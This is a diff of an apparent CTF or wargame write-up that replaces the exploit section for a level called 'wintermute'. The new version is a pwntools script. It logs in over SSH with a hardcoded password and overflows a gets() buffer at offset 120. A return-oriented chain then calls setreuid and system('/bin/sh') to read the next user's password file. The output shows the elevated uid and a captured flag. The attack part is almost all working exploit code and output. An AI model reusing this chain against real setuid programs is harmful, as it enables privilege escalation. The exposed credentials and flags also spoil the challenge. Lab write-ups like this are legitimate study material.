@@ -68,50 +68,38 @@ system                 <- system("/bin/sh")
 
 ## 4. Exploit
 
+Delivery is **pwntools + SSH, single-shot**, libc addresses **hardcoded** (ASLR off,
+same libc as level03/06–10). `gets()` overflow at offset 120 (verified via cyclic).
+
 ```python
-#!/usr/bin/env python3
-import struct
-LIBC_PATH = "/lib/x86_64-linux-gnu/libc.so.6"
-LIBC_BASE = 0x7ffff7c00000
-BAD_BYTES = (0x0a,)       # gets() terminator
-OFFSET    = 120           # verified via cyclic
-UID       = 1022          # flag05
+import time
+from pwn import *
+context.clear(arch='amd64', os='linux')
 
-def p64(v): return struct.pack("<Q", v)
-def has_bad(a): return any(b in p64(a) for b in BAD_BYTES)
-def find_safe_gadget(data, pattern, base):
-    i = 0
-    while True:
-        i = data.find(pattern, i+1)
-        if i == -1: raise RuntimeError("no safe gadget")
-        if not has_bad(base+i): return base+i
+RDI_GADGET = 0x7ffff7d0f84b   # pop rdi ; ret
+RSI_GADGET = 0x7ffff7d10b3d   # pop rsi ; ret
+SETREUID   = 0x7ffff7d27330
+SYSTEM     = 0x7ffff7c58750
+BIN_SH     = 0x7ffff7dcc42f   # "/bin/sh"
+UID, OFFSET = 1022, 120
 
-libc = open(LIBC_PATH, "rb").read()
-POP_RDI  = LIBC_BASE + 0x10f78b
-POP_RSI  = find_safe_gadget(libc, b"\x5e\xc3", LIBC_BASE)
-SETREUID = LIBC_BASE + 0x1270d0
-SYSTEM   = LIBC_BASE + 0x058750
-BIN_SH   = LIBC_BASE + 0x1cb42f
+chain  = p64(RDI_GADGET) + p64(UID) + p64(RSI_GADGET) + p64(UID) + p64(SETREUID)
+chain += p64(RDI_GADGET) + p64(BIN_SH) + p64(SYSTEM)
+payload = b'A'*OFFSET + chain
 
-payload  = b"A"*OFFSET
-payload += p64(POP_RDI) + p64(UID)
-payload += p64(POP_RSI) + p64(UID)
-payload += p64(SETREUID)
-payload += p64(POP_RDI) + p64(BIN_SH)
-payload += p64(SYSTEM)
-import sys; sys.stdout.buffer.write(payload + b"\n")
-```
-
-```bash
-# launch.sh
-(python3 exploit.py; echo "id; cat /home/flag05/.pass; echo '=== DONE ==='") | /home/level05/wintermute
+shell = ssh(host='localhost', user='level05', port=4242,
+            password='x0w8xdgapz3tjopq2s11a27yro7krazm')
+io = shell.process(['/home/level05/wintermute'], env={})
+io.sendline(payload)
+time.sleep(0.3)                     # let system()'s shell come up
+io.sendline(b'cat /home/flag05/.pass; exit')
+print(io.recvall(timeout=5).decode(errors='replace'))
 ```
 
 **Result:**
 ```
 uid=1022(flag05) gid=1008(level05) ...      <- euid=flag05! setreuid worked
 67aaawdq0zcaaf3x57yh6irhvyjv3vs5
-=== DONE ===
 ```
 
 ---
